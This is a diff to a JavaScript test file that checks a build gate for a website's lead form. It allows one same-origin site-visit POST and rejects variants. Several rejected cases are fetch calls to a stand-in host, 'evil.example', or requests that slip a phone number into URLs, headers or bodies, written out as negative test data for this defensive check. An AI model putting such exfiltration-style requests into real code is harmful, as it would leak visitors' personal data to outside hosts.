@@ -77,4 +77,35 @@ check(sourceLeadTransportAllowed([...sourceFiles, { path: 'src/components/BadFor
 check(sourceLeadTransportAllowed([...sourceFiles, { path: 'src/components/BadForm.tsx', content: "globalThis['fetch']('https://evil.example/submit',{method:'POST'})" }]), false)
 check(sourceLeadTransportAllowed([...sourceFiles, { path: 'src/components/BadForm.tsx', content: "fetch(new Request('https://evil.example/submit',{method:'POST'}))" }]), false)
 
+const safeSiteVisitPost = "fetch('/site-visits.php',{method:'POST',mode:'same-origin',credentials:'omit',cache:'no-store',referrerPolicy:'no-referrer',headers:{Accept:'application/json','X-Banger-Visit':'1'}})"
+const visitorFile = { path: 'src/components/analytics/SiteVisitorStats.tsx', content: safeSiteVisitPost }
+const compiledVisitorFile = { path: 'dist/_next/static/chunks/visitor-test.js', content: safeSiteVisitPost }
+const compiledLeadFile = { path: 'dist/_next/static/chunks/lead.js', content: `fetch("${endpoint}",{method:"POST"})` }
+check(sourceLeadTransportAllowed([...sourceFiles, visitorFile]), true)
+check(compiledLeadEndpointPresent([compiledLeadFile, compiledVisitorFile], endpoint), true)
+check(sourceLeadTransportAllowed([...sourceFiles, visitorFile, visitorFile]), false)
+check(sourceLeadTransportAllowed([...sourceFiles, { ...visitorFile, path: 'src/components/Other.tsx' }]), false)
+check(compiledLeadEndpointPresent([compiledLeadFile, { ...compiledVisitorFile, path: 'other.js' }], endpoint), false)
+for (const unsafe of [
+  safeSiteVisitPost.replace("'/site-visits.php'", "'https://evil.example/site-visits.php'"),
+  safeSiteVisitPost.replace("'/site-visits.php'", "'/site-visits.php?phone=123'"),
+  safeSiteVisitPost.replace("'/site-visits.php'", 'target'),
+  safeSiteVisitPost.replace("method:'POST'", "method:'POST',body:JSON.stringify({phone})"),
+  safeSiteVisitPost.replace("method:'POST'", "method:'POST',body:undefined"),
+  safeSiteVisitPost.replace("method:'POST'", "method:'POST',data:{phone}"),
+  safeSiteVisitPost.replace("method:'POST'", "method:'POST',...options"),
+  safeSiteVisitPost.replace("credentials:'omit'", "credentials:'include'"),
+  safeSiteVisitPost.replace("mode:'same-origin'", "mode:'cors'"),
+  safeSiteVisitPost.replace("cache:'no-store'", "cache:'default'"),
+  safeSiteVisitPost.replace("referrerPolicy:'no-referrer'", "referrerPolicy:'origin'"),
+  safeSiteVisitPost.replace("'X-Banger-Visit':'1'", "'X-Banger-Visit':'1','X-Phone':phone"),
+  safeSiteVisitPost.replace("'X-Banger-Visit':'1'", "'X-Banger-Visit':phone"),
+  safeSiteVisitPost.replace("Accept:'application/json'", "Accept:'text/html'"),
+  safeSiteVisitPost.replace("method:'POST'", "method:'POST',method:'POST'"),
+  safeSiteVisitPost.replace(/\)$/, ',payload)'),
+]) {
+  check(sourceLeadTransportAllowed([...sourceFiles, { ...visitorFile, content: unsafe }]), false)
+  check(compiledLeadEndpointPresent([compiledLeadFile, { ...compiledVisitorFile, content: unsafe }], endpoint), false)
+}
+
 console.log(`Compiled lead artifact gate: ${cases} cases PASS`)
